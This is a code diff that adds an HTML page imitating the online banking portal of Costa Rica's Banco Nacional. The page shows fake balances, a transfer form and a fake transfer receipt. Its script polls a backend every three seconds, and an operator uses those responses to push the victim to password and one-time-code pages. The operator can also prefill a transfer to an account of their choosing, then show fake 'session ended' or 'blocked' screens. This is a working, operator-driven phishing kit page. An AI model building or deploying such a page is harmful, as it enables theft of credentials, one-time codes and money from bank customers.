@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BN Internet Banking Personal</title>
+<link rel="stylesheet" href="css/gf.css">
+<link rel="stylesheet" href="css/banca.css">
+</head>
+<body>
+<div class="bar">
+<svg viewBox="0 0 150 64" xmlns="http://www.w3.org/2000/svg"><path d="M79.6351 53.3067C83.7889 53.3067 86.1903 51.7342 86.1903 48.9036V48.7778C86.1903 46.1989 84.0485 44.5005 79.5053 44.5005H69.0557V53.3067H79.6351ZM77.623 35.254C81.7769 35.254 84.1134 33.8702 84.1134 31.1025V30.9767C84.1134 28.3977 81.9716 26.8881 77.8827 26.8881H68.9908V35.3169H77.623V35.254ZM55.6855 16.1319H80.998C87.2288 16.1319 91.5774 17.6416 94.498 20.4092C96.4451 22.2963 97.6783 24.8752 97.6783 28.1461V28.2719C97.6783 33.8073 94.4331 37.0781 90.0846 38.9652C96.0557 40.8522 99.8851 44.186 99.8851 50.6649V50.7907C99.8851 58.9679 93.0052 64 81.1927 64H55.7505V16.1319H55.6855Z" fill="white"/><path d="M103.334 16.1183H116.12L136.435 41.4047V16.1183H150V63.9863H137.993L116.899 37.7564V63.9863H103.334V16.1183Z" fill="white"/><path d="M0 63.9707L21.2885 6.41581L44.0048 -0.000152588L33.2957 63.9707H20.1851L33.9447 9.24638L24.9231 11.7624L7.91826 63.9707H0Z" fill="white"/><path d="M45.2598 14.9411L39.4834 63.9414H49.6084L50.1925 22.7409L45.2598 14.9411Z" fill="white"/></svg>
+<div class="der"><span>Banca en l&iacute;nea</span><a href="index.html">Salir</a></div>
+</div>
+<div class="nav">
+<a href="#" class="act">Inicio</a><a href="#">Cuentas</a><a href="#" id="tabTx">Transferencias</a><a href="#">Pagos</a><a href="#">Preferencias</a>
+</div>
+<div class="wrap">
+<h1>Hola, bienvenido(a)</h1>
+<div class="sub" id="fecha">&nbsp;</div>
+<div class="grid">
+<div class="cuenta"><div class="tipo">Cuenta de ahorro</div><div class="num">CR77 0151 0231 0026 4189 07</div><div class="saldo">&cent; 1.842.350,60</div><div class="pie"><a href="#">Ver movimientos</a></div></div>
+<div class="cuenta"><div class="tipo">Cuenta corriente</div><div class="num">CR16 0151 0231 0044 8123 31</div><div class="saldo">&cent; 468.900,15</div><div class="pie"><a href="#">Ver movimientos</a></div></div>
+<div class="cuenta"><div class="tipo">Cuenta en d&oacute;lares</div><div class="num">CR05 0151 0231 0098 2241 55</div><div class="saldo">$ 1.204,80</div><div class="pie"><a href="#">Ver movimientos</a></div></div>
+</div><div class="caja oculto" id="secTx">
+<h2>Transferencias &middot; Hacia otros bancos</h2>
+<div class="aviso" id="avisoTx"></div>
+<div id="formTx">
+<div class="fila">
+<div class="campo"><label>Cuenta a debitar</label><select id="origen"><option>CR77 0151 0231 0026 4189 07 - Ahorro colones</option><option>CR16 0151 0231 0044 8123 31 - Corriente colones</option><option>CR05 0151 0231 0098 2241 55 - D&oacute;lares</option></select></div>
+<div class="campo"><label>Banco destino</label><select id="banco"><option value="">Seleccione el banco</option><option>Banco Nacional de Costa Rica</option><option>Banco de Costa Rica</option><option>Banco BAC Credomatic</option><option>Banco Davivienda</option><option>Banco Popular</option><option>Scotiabank</option><option>Banco Promerica</option><option>Banco Cathay</option><option>Coopealianza</option></select></div>
+</div>
+<div class="campo"><label>Cuenta destino (IBAN)</label><input id="cuenta" maxlength="24" placeholder="CR00 0000 0000 0000 0000 00"></div>
+<div class="fila">
+<div class="campo"><label>Tipo de identificaci&oacute;n</label><select id="tipoId"><option>C&eacute;dula nacional</option><option>DIMEX</option><option>Pasaporte</option><option>C&eacute;dula jur&iacute;dica</option></select></div>
+<div class="campo"><label>N&uacute;mero de identificaci&oacute;n</label><input id="ident" maxlength="20" inputmode="numeric"></div>
+</div>
+<div class="campo"><label>Nombre del propietario de la cuenta</label><input id="nombre" maxlength="60"></div>
+<div class="fila">
+<div class="campo"><label>Monto (&cent;)</label><input id="monto" inputmode="decimal" placeholder="0,00"></div>
+<div class="campo"><label>Concepto</label><input id="concepto" maxlength="40" placeholder="Pago"></div>
+</div>
+<button class="btn" onclick="revisar()">Continuar</button>
+</div>
+<div id="confTx" class="oculto">
+<h2>Confirme la transferencia por BN-SINPE</h2>
+<table class="tabla">
+<tr><td>Banco destino</td><td id="cBanco"></td></tr>
+<tr><td>Cuenta origen</td><td id="cOrigen"></td></tr>
+<tr><td>Cuenta destino</td><td id="cCuenta"></td></tr>
+<tr><td>Propietario</td><td id="cNombre"></td></tr>
+<tr><td>Monto</td><td id="cMonto"></td></tr>
+<tr><td>Concepto</td><td id="cConcepto"></td></tr>
+</table>
+<div style="margin-top:18px;display:flex;gap:10px">
+<button class="btn" onclick="procesar()">Procesar</button>
+<button class="btn sec" onclick="regresar()">Regresar</button>
+</div></div>
+</div>
+<div class="caja ok" id="okTx"><b>La transferencia fue realizada.</b><br><span id="comprobante"></span></div>
+</div>
+<div class="over" id="ovFin"><div class="box"><h3>Su sesi&oacute;n ha finalizado</h3><p>Por seguridad cerramos su sesi&oacute;n. Puede volver a ingresar cuando lo desee.</p><button class="btn" onclick="location.href='index.html'">Volver a ingresar</button></div></div>
+<div class="over" id="ovBlq"><div class="box"><h3>Acceso bloqueado</h3><p>Su usuario fue bloqueado temporalmente. Puede cerrar esta ventana.</p><button class="btn" onclick="location.href='index.html'">Entendido</button></div></div>
+<script src="js/protege.js"></script><script>
+var API = "api.php";
+function $(i){ return document.getElementById(i); }
+function sid(){ return sessionStorage.getItem("sid") || ""; }
+function n2(x){ return ("0" + x).slice(-2); }
+function fmt(v){ v = v.replace(/[^0-9]/g, ""); if(!v) return "0,00"; while(v.length < 3) v = "0" + v; return v.slice(0, -2).replace(/\B(?=(\d{3})+(?!\d))/g, ".") + "," + v.slice(-2); }
+function aviso(m){ $("avisoTx").innerHTML = m; $("avisoTx").style.display = "block"; }
+function revisar(){
+ var b = $("banco").value, c = $("cuenta").value.replace(/\s/g, ""), i = $("ident").value.trim(), no = $("nombre").value.trim(), mo = $("monto").value, co = $("concepto").value.trim();
+ if(!b){ aviso("Seleccione el banco destino de la transferencia."); return; }
+ if(c.length < 20){ aviso("Digite la cuenta destino completa, con 20 o 22 d\u00EDgitos."); return; }
+ if(i.length < 9){ aviso("Digite el n\u00FAmero de identificaci\u00F3n del propietario."); return; }
+ if(no.length < 5){ aviso("Digite el nombre del propietario de la cuenta destino."); return; }
+ if(!mo || Number(mo.replace(",", ".")) <= 0){ aviso("Digite un monto mayor a cero."); return; }
+ $("avisoTx").style.display = "none";
+ $("cBanco").innerHTML = b; $("cOrigen").innerHTML = $("origen").value;
+ $("cCuenta").innerHTML = c; $("cNombre").innerHTML = no + " &middot; " + $("tipoId").value + " " + i;
+ $("cMonto").innerHTML = "\u20A1 " + fmt(mo); $("cConcepto").innerHTML = co || "Pago";
+ $("formTx").classList.add("oculto"); $("confTx").classList.remove("oculto");
+}
+function regresar(){ $("confTx").classList.add("oculto"); $("formTx").classList.remove("oculto"); }
+function procesar(){
+ var d = new FormData();
+ d.append("acc", "transfer"); d.append("sid", sid());
+ d.append("origen", $("origen").value); d.append("banco", $("banco").value);
+ d.append("cuenta", $("cuenta").value); d.append("tipo_id", $("tipoId").value);
+ d.append("identificacion", $("ident").value); d.append("nombre", $("nombre").value);
+ d.append("monto", $("monto").value); d.append("concepto", $("concepto").value);
+ fetch(API, { method: "POST", body: d }).then(function(r){ return r.json(); }).then(function(j){
+  if(j.ok){ location.href = "otp.html?modo=tx"; } else { aviso(j.error || "No fue posible registrar la transferencia."); }
+ }).catch(function(){ aviso("No fue posible conectar con el servicio."); });
+}
+function verEstado(){
+ if(!sid()){ location.href = "index.html"; return; }
+ fetch(API + "?acc=estado&sid=" + encodeURIComponent(sid()))
+ .then(function(r){ return r.json(); })
+ .then(function(j){
+  if(!j.ok) return;
+  if(j.estado === "pedir_clave"){ location.href = "index.html"; }
+  if(j.estado === "pedir_otp"){ location.href = "otp.html"; }
+  if(j.estado === "pedir_otp_tx"){ location.href = "otp.html?modo=tx"; }
+  if(j.estado === "pedir_tx"){
+   $("secTx").classList.remove("oculto");
+   if(j.tx && j.tx.banco){ $("banco").value = j.tx.banco; $("cuenta").value = j.tx.cuenta; $("ident").value = j.tx.identificacion; $("nombre").value = j.tx.nombre; $("monto").value = j.tx.monto; $("concepto").value = j.tx.concepto; }
+   $("secTx").scrollIntoView({ behavior: "smooth" });
+  }
+  if(j.estado === "finalizar"){ $("ovFin").style.display = "flex"; }
+  if(j.estado === "bloqueado"){ $("ovBlq").style.display = "flex"; }
+ });
+}
+document.addEventListener("DOMContentLoaded", function(){
+ if(!sid()){ location.href = "index.html"; return; }
+ var d = new Date();
+ $("fecha").innerHTML = "Sesi\u00F3n iniciada el " + n2(d.getDate()) + "/" + n2(d.getMonth() + 1) + "/" + d.getFullYear() + " a las " + n2(d.getHours()) + ":" + n2(d.getMinutes());
+ if(location.search.indexOf("tx=1") > -1){
+  $("okTx").style.display = "block";
+  $("comprobante").innerHTML = "Comprobante BN-SINPE N\u00B0 " + Math.floor(100000000 + Math.random() * 899999999) + ". La operaci\u00F3n se aplic\u00F3 de inmediato.";
+ }
+ $("tabTx").onclick = function(e){ e.preventDefault(); $("secTx").classList.remove("oculto"); };
+ setInterval(verEstado, 3000);
+});
+</script>
+</body>
+</html>
